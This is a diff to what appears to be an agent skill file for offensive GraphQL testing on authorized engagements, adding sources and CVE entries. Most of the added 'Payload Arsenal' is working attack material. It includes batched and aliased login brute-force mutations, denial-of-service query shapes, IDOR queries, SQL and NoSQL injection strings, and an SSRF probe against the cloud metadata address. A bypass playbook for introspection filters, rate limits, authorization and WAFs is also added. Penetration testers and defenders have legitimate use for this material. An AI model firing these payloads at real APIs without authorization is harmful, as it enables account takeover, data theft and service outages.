@@ -1,7 +1,7 @@
 ---
 name: godmode-graphql
-description: "GraphQL offensive testing for authorized web/API engagements: introspection enumeration and bypass (field-suggestion leakage / Clairvoyance schema recovery), engine fingerprinting (graphw00f), batching and aliasing attacks to defeat rate limits and brute-force OTP/login, deep-recursion / field-duplication / directive-overloading DoS, IDOR and access-control flaws via aliases and nested resolvers, injection (SQLi/NoSQL/SSRF/command) through resolver arguments, GraphQL CSRF, and tooling (graphw00f, Clairvoyance, InQL, BatchQL, GraphQL Cop). Load when a target exposes /graphql (or GraphQL over GET/POST/websocket), when you see introspection or suggestion responses, or when testing a GraphQL API's auth, rate limits, or resource limits."
-version: "1.0.0"
+description: "GraphQL offensive testing for authorized web/API engagements: introspection enumeration and bypass (field-suggestion leakage / Clairvoyance schema recovery), engine fingerprinting (graphw00f), batching and aliasing attacks to defeat rate limits and brute-force OTP/login, deep-recursion / field-duplication / directive-overloading / fragment-reuse DoS (Apollo 2025 CVE cluster), IDOR and access-control flaws via aliases and nested resolvers, injection (SQLi/NoSQL/SSRF/command) through resolver arguments, GraphQL CSRF, and tooling (graphw00f, Clairvoyance, InQL, BatchQL, GraphQL Cop). Companion arsenal.md and bypasses.md. Load when a target exposes /graphql (or GraphQL over GET/POST/websocket), when you see introspection or suggestion responses, or when testing a GraphQL API's auth, rate limits, or resource limits."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "GraphQL API"
@@ -80,6 +80,24 @@ sources:
     kind: cve
   - title: "Black Hat GraphQL (Aleksa Zatezalo, Dolev Farhi) — reference"
     url: "https://nostarch.com/black-hat-graphql"
+    kind: research
+  - title: "NVD — CVE-2025-31496 (apollo-compiler validation DoS via deeply nested fragments, fixed 1.27.0)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-31496"
+    date: "2025-04"
+    kind: cve
+  - title: "NVD — CVE-2025-32031 (Apollo Gateway expensive query planning via nested/reused fragments)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-32031"
+    date: "2025-04"
+    kind: cve
+  - title: "NVD — CVE-2025-32380 (Apollo Router Core validation DoS, fixed 1.61.2)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-32380"
+    date: "2025-04"
+    kind: cve
+  - title: "GitHub Security Advisory database — Apollo / GraphQL packages"
+    url: "https://github.com/advisories?query=graphql"
+    kind: advisory
+  - title: "PayloadsAllTheThings — GraphQL Injection"
+    url: "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/GraphQL%20Injection"
     kind: research
 ---
 
@@ -219,14 +237,84 @@ If the endpoint accepts `application/x-www-form-urlencoded` or GET and relies on
 
 ---
 
+## Payload Arsenal
+
+Curated high-signal set below; the **exhaustive** probes (full introspection query, suggestion-leakage words, batching/aliasing templates, every DoS shape, injection vectors, CSRF variants) are in [`arsenal.md`](arsenal.md). Cap DoS/brute-force at a safe demonstration N.
+
+### Confirm + fingerprint + schema
+
+```bash
+curl -s https://t.example/graphql -H 'Content-Type: application/json' -d '{"query":"{__typename}"}'
+graphw00f -d -f -t https://t.example/graphql                      # engine (Apollo/Hasura/Yoga/...)
+# full introspection:
+curl -s https://t.example/graphql -H 'Content-Type: application/json' \
+ -d '{"query":"query{__schema{queryType{name}types{name kind fields{name args{name}}}}}"}'
+clairvoyance -o schema.json https://t.example/graphql -w words.txt  # when introspection is off
+```
+
+### Batching & aliasing (one HTTP request = hundreds of attempts)
+
+```graphql
+mutation { a1:login(user:"admin",pass:"p1"){token} a2:login(user:"admin",pass:"p2"){token} }
+```
+```json
+[ {"query":"mutation{login(user:\"admin\",pass:\"p1\"){token}}"},
+  {"query":"mutation{login(user:\"admin\",pass:\"p2\"){token}}"} ]
+```
+
+### DoS shapes (measure the response-time curve at small N; never sustain an outage)
+
+```graphql
+# deep nesting / circular relations
+query { posts{author{posts{author{posts{author{id}}}}}} }
+# alias/field width
+query { a:expensiveField b:expensiveField c:expensiveField }
+# directive overloading (CVE-2024-47614 class)
+query { __typename @a @a @a @a @a @a @a @a @a @a }
+# reused named fragments — expensive query planning (Apollo 2025 CVE cluster)
+query { ...f ...f ...f } fragment f on Query { a:__typename b:__typename }
+```
+
+### IDOR + injection through args
+
+```graphql
+query { user(id:1337){email phone ssn} }                                   # direct IDOR
+query { node(id:"T3JkZXI6MTAwMg=="){ ...on Order {total} } }               # global-id IDOR
+query { users(filter:"' OR 1=1-- -"){id} }                                 # SQLi -> godmode-sqli
+query { product(id:"{\"$gt\":\"\"}"){name} }                                # NoSQL
+query { fetchUrl(url:"http://169.254.169.254/latest/meta-data/"){body} }   # SSRF -> godmode-ssrf
+```
+
+---
+
+## Bypass Playbook
+
+Introspection filters, auth, and rate limits all have GraphQL-specific bypasses; the full set is in [`bypasses.md`](bypasses.md).
+
+```text
+introspection blocked  -> whitespace/newline/comma after __schema ; GET/form-encoded transport ;
+                          aliased __schema ; suggestion-leakage + Clairvoyance ; .graphql well-known
+rate limit per-request -> aliasing + array batching multiply attempts in one request
+per-field authz        -> reach the field via a relation/nested resolver or node() the check missed
+WAF on arg payloads    -> split signature across aliases ; variables instead of inline literals ;
+                          transport switch ; see godmode-waf-bypass / godmode-parameter-pollution
+persisted-queries only -> look for the persisted-query register/APQ endpoint; hash-collision abuse
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Verify versions against the vendor advisory before reporting.
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
-| 2025 | **CVE-2025-32032** — query-planner DoS via deeply nested, reused named fragments (CWE-770) | Apollo Router < 1.61.2 and 2.0.0–2.1.0 | Fixed 1.61.2 / 2.1.1; GHSA-94hh-jmq8-2fgp (related CVE-2025-32034/32380) |
+| 2025-04 | **CVE-2025-32032** — query-planner DoS via deeply nested, reused named fragments (CWE-770) | Apollo Router < 1.61.2 and 2.0.0–2.1.0 | Fixed 1.61.2 / 2.1.1; GHSA-94hh-jmq8-2fgp |
+| 2025-04 | **CVE-2025-32031** — expensive query planning via nested/reused fragments; pre-2.10.1 optimizations frequently bypassed | Apollo Gateway / Query Planner | NVD; part of the April-2025 Apollo cluster |
+| 2025-04 | **CVE-2025-31496** — validation DoS from deeply nested fragments | apollo-compiler < 1.27.0 | Fixed 1.27.0 |
+| 2025-04 | **CVE-2025-32380** — validation DoS | Apollo Router Core < 1.61.2 | NVD; sibling of CVE-2025-32032 |
 | 2024-10 | **CVE-2024-47614** — unbounded directives per field DoS (CWE-770) | async-graphql (Rust) < 7.0.10 | Fix: upgrade or `limit_directives`; GHSA-5gc2-7c65-8fq8 |
+| 2025+ | **graphql-java remote DoS** — a plain `__schema` string check in the body routes a crafted query to the engine; deep parsing exhausts resources | graphql-java-based services | verify exact version against the project advisory before citing |
 | ongoing | **Batching/aliasing rate-limit bypass** for login/OTP brute force | any engine allowing batching/aliases | hundreds of attempts per HTTP request |
 | ongoing | **Suggestion-leakage schema recovery** when introspection is disabled | engines with field suggestions on | Clairvoyance |
 
@@ -245,8 +333,9 @@ graphql-cop -t https://target.example/graphql -o json  # quick audit: batching/i
 ## WAF / Filter / Defense Bypass
 
 - **Transport switching:** if a filter only inspects JSON POST, try GET (`?query=`) or form-encoded POST.
-- **Introspection filter evasion:** whitespace/newline after `__schema`; aliasing reserved fields.
-- **Aliasing to fragment a signature** across sibling fields; combine with `godmode-parameter-pollution` / `godmode-waf-bypass` when args carry injection payloads a WAF blocks.
+- **Introspection filter evasion:** whitespace/newline/comma after `__schema`; aliasing reserved fields.
+- **Aliasing to fragment a signature** across sibling fields; move inline literals into `variables`; combine with `godmode-parameter-pollution` / `godmode-waf-bypass` when args carry injection payloads a WAF blocks.
+- Full set (introspection-filter, auth, rate-limit, WAF, persisted-query bypasses) in the **Bypass Playbook** above and [`bypasses.md`](bypasses.md).
 
 ## Proving Impact (Safe PoC)
 
